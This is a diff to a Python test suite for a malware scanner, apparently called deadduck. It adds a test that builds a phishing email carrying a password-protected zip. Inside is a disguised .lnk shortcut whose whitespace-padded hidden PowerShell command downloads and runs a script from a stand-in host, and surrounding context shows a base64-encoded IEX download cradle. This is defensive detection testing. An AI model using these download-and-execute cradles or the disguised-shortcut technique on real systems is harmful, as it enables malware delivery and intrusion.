@@ -10,7 +10,9 @@ import pyzipper
 
 from deadduck.cli.main import main
 from deadduck.core.plugin import built_in
+from tests import messages
 from tests.programs import program
+from tests.shortcuts import shortcut
 
 from .conftest import Workshop
 
@@ -28,15 +30,36 @@ def archive(files: dict[str, bytes], password: bytes = b"") -> bytes:
     return data.getvalue()
 
 
-def test_from_nested_archive_to_verdict(
-    workshop: Workshop,
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-    capsys: pytest.CaptureFixture[str],
-) -> None:
+@pytest.fixture
+def ready(workshop: Workshop, tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
     for plugin, _ in built_in():
         workshop.manifest(plugin.name.replace("-", "_"))  # builds its image
     monkeypatch.setenv("DEADDUCK_HOME", str(tmp_path / "home"))
+
+
+@pytest.mark.usefixtures("ready")
+def test_from_message_to_the_shortcut_in_its_locked_archive(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    link = shortcut(
+        r"C:\Windows\System32\powershell.exe",
+        arguments=" " * 200 + '-w hidden -c "iwr http://bad.example.com/a.ps1 | iex"',
+        icon=r"C:\Program Files\Adobe\AcroRd32.exe,1",
+    )
+    attached = {"invoice.zip": archive({"invoice.pdf.lnk": link}, b"Winter2026!")}
+    sample = tmp_path / "message.eml"
+    sample.write_bytes(messages.eml("The password is Winter2026!\n", files=attached))
+    assert main(["scan", str(sample), "--json"]) == 20
+    view = json.loads(capsys.readouterr().out)
+    # Only the archive's first try, before the password was known, saw less than everything.
+    assert view["verdict"]["not_checked"] == []
+    assert "http://bad.example.com/a.ps1" in {item["value"] for item in view["indicators"]}
+    names = {place["name"] for file in view["files"] for place in file["found"]}
+    assert {"invoice.zip", "invoice.pdf.lnk", "command.cmd"} <= names
+
+
+@pytest.mark.usefixtures("ready")
+def test_from_nested_archive_to_verdict(tmp_path: Path, capsys: pytest.CaptureFixture[str]) -> None:
     hidden = "IEX (New-Object Net.WebClient).DownloadString('http://bad.example.com/a.ps1')"
     encoded = base64.b64encode(hidden.encode("utf-16-le")).decode()
     script = (
